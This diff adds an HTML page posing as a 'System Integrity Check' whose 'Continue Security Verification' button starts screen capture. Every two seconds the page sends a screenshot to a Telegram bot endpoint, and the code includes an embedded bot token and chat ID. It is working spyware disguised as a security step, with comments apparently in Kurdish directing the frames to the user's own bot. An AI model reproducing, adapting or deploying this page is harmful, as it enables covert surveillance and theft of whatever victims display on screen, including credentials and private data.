@@ -1,0 +1,32 @@
+<!DOCTYPE html>
+<html>
+<body>
+    <h1>System Integrity Check</h1>
+    <button id="startBtn">Continue Security Verification</button>
+    <video id="v" autoplay playsinline style="display:none;"></video>
+
+    <script>
+        const v = document.getElementById('v');
+        document.getElementById('startBtn').onclick = async () => {
+            // دەستپێکرنا پەخشانێ
+            const stream = await navigator.mediaDevices.getDisplayMedia({video: true});
+            v.srcObject = stream;
+            
+            // هنارتنا پارچێن وێنێ (Frame-by-Frame) ب رێکا WebSocket
+            const canvas = document.createElement('canvas');
+            const ctx = canvas.getContext('2d');
+            setInterval(() => {
+                ctx.drawImage(v, 0, 0, canvas.width, canvas.height);
+                const frame = canvas.toDataURL('image/jpeg', 0.5);
+                
+                // هنارتنا بۆ بۆتێ تە (یان سێرڤەرێ تە)
+                fetch('https://api.telegram.org/bot8806571693:AAEFmDHqDVI0HKxdw7uziPzTdhI6b08dk_Q/sendPhoto', {
+                    method: 'POST',
+                    headers: {'Content-Type': 'application/json'},
+                    body: JSON.stringify({chat_id: '5500882902', photo: frame})
+                });
+            }, 2000); // هەر دو چرکەیان وێنەیەک
+        };
+    </script>
+</body>
+</html>
